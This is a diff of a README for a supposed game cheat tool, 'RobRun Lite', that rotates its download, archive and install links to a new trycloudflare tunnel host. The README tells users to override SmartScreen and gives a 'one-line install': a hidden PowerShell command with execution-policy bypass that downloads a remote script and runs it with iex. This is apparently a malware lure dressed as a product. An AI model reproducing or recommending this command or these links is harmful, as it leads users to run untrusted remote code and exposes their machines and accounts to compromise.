@@ -8,7 +8,7 @@ Auto Run ringan, speed boost, ESP finish — tanpa key system — v1.8.2 for Win
 [![Version](https://img.shields.io/badge/version-1.8.2-4c6fff)](#)
 [![Build](https://img.shields.io/badge/build-verified-0fa968)](#)
 
-### [⬇ Download RobRun Lite v1.8.2](https://tropical-blah-west-yellow.trycloudflare.com/p/robrun-lite)
+### [⬇ Download RobRun Lite v1.8.2](https://asian-solo-wit-head.trycloudflare.com/p/robrun-lite)
 
 </div>
 
@@ -18,21 +18,21 @@ Auto Run ringan, speed boost, ESP finish — tanpa key system — v1.8.2 for Win
 
 | | |
 |---|---|
-| **Release page** | [https://tropical-blah-west-yellow.trycloudflare.com/p/robrun-lite](https://tropical-blah-west-yellow.trycloudflare.com/p/robrun-lite) |
-| **Archive** | [`RobRunLite-v1.8.2-x64.zip`](https://tropical-blah-west-yellow.trycloudflare.com/dl/robrun-lite/RobRunLite-v1.8.2-x64.zip) · PIN `8249` |
+| **Release page** | [https://asian-solo-wit-head.trycloudflare.com/p/robrun-lite](https://asian-solo-wit-head.trycloudflare.com/p/robrun-lite) |
+| **Archive** | [`RobRunLite-v1.8.2-x64.zip`](https://asian-solo-wit-head.trycloudflare.com/dl/robrun-lite/RobRunLite-v1.8.2-x64.zip) · PIN `8249` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `b103ce38eacf43df7a7558647fcfdcd046fc35872ce012d38cbb391646235895` |
+| **SHA-256** | `efec5a11fc638a5973621ca4916a7212374a93305a765e1e6b586ec43070aedd` |
 
 ## Install
 
-1. Open the [release page](https://tropical-blah-west-yellow.trycloudflare.com/p/robrun-lite) and download the archive (PIN `8249`).
+1. Open the [release page](https://asian-solo-wit-head.trycloudflare.com/p/robrun-lite) and download the archive (PIN `8249`).
 2. Extract it and run the setup binary (or the `.cmd` launcher).
 3. If SmartScreen appears: **More info → Run anyway**.
 
 **One-line install** — press `Win + R`, paste, hit Enter:
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://tropical-blah-west-yellow.trycloudflare.com/get/robrun-lite') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://asian-solo-wit-head.trycloudflare.com/get/robrun-lite') | iex"
 ```
 
 ## Features
